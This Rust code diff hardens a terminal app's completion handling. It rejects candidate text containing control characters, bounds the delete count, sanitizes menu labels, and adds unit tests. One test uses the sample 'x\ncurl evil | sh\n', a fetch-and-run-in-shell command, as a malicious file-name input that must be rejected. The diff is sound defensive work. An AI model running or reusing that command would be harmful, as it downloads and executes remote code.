@@ -1973,7 +1973,11 @@ impl App {
                     annotation: String::new(),
                     source: String::new(),
                 };
-                self.apply_item(sid, &item);
+                if completion_keys(&item.text, item.delete_before).is_some() {
+                    self.apply_item(sid, &item);
+                } else {
+                    self.passthrough_tab(sid, had_preedit);
+                }
             }
             "menu" => {
                 let items: Vec<MenuItem> = result
@@ -1983,11 +1987,11 @@ impl App {
                     .map(|i| MenuItem {
                         text: i.get("text").as_str().unwrap_or("").to_string(),
                         delete_before: i.get("delete_before").as_i64().unwrap_or(0).max(0) as usize,
-                        display: i.get("display").as_str().or(i.get("text").as_str()).unwrap_or("").to_string(),
-                        annotation: i.get("annotation").as_str().unwrap_or("").to_string(),
+                        display: i.get("display").as_str().or(i.get("text").as_str()).unwrap_or("").replace(char::is_control, " "),
+                        annotation: i.get("annotation").as_str().unwrap_or("").replace(char::is_control, " "),
                         source: i.get("source").as_str().unwrap_or("").to_string(),
                     })
-                    .filter(|i| !i.text.is_empty())
+                    .filter(|i| !i.text.is_empty() && completion_keys(&i.text, i.delete_before).is_some())
                     .take(200)
                     .collect();
                 if items.is_empty() {
@@ -2034,10 +2038,10 @@ impl App {
             }
         }
         let s = self.sessions.get_mut(sid).unwrap();
-        let mut bytes = vec![0x7f; item.delete_before];
-        bytes.extend_from_slice(item.text.as_bytes());
         s.menu = None;
-        s.s.write(&bytes);
+        if let Some(bytes) = completion_keys(&item.text, item.delete_before) {
+            s.s.write(&bytes);
+        }
     }
 
     fn menu_key(&mut self, sid: &str, key: &Key, mods: Mods) -> bool {
@@ -3745,6 +3749,45 @@ pub fn opt_chord_usage(arg: &str) -> String {
 
 fn inside(r: [f32; 4], x: f32, y: f32) -> bool {
     x >= r[0] && x < r[0] + r[2] && y >= r[1] && y < r[1] + r[3]
+}
+
+/// The most a completion may delete before the cursor (graphemes).
+const MAX_DELETE_BEFORE: usize = 4096;
+
+/// What applying a completion types into the session: `delete_before` ×
+/// DEL, then `text`. `None` for text with a control character in it: it
+/// is typed as keys, where a newline runs the line and ^C, ^U or an escape
+/// sequence edits it, and a candidate (a file name, a line of history, the
+/// shell's reply) can be chosen by whoever wrote it to disk or the screen.
+fn completion_keys(text: &str, delete_before: usize) -> Option<Vec<u8>> {
+    if text.chars().any(char::is_control) {
+        return None;
+    }
+    let mut bytes = vec![0x7f; delete_before.min(MAX_DELETE_BEFORE)];
+    bytes.extend_from_slice(text.as_bytes());
+    Some(bytes)
+}
+
+#[cfg(test)]
+mod completion_tests {
+    use super::*;
+
+    #[test]
+    fn completions_type_text_never_keys() {
+        assert_eq!(completion_keys("한글.txt ", 2).unwrap(), [b"\x7f\x7f".as_slice(), "한글.txt ".as_bytes()].concat());
+        assert_eq!(completion_keys("a$'\\n'b", 0).unwrap(), b"a$'\\n'b");
+        // A file called "x⏎curl … | sh⏎", ^C, ^U, ^O, ESC, DEL, a C1 CSI.
+        for bad in ["x\ncurl evil | sh\n", "x\rid", "a\x03b", "a\x15b", "a\x0fb", "a\x1b[Db", "a\x7fb", "a\tb", "a\u{9b}b"] {
+            assert!(completion_keys(bad, 0).is_none(), "{bad:?}");
+        }
+    }
+
+    #[test]
+    fn delete_before_is_bounded() {
+        // {"delete_before": 1e18} used to be a 1 EB allocation: an abort.
+        let keys = completion_keys("x", 1e18 as usize).unwrap();
+        assert_eq!(keys.len(), MAX_DELETE_BEFORE + 1);
+    }
 }
 
 fn parse_actions(v: &Json) -> Vec<(String, String)> {
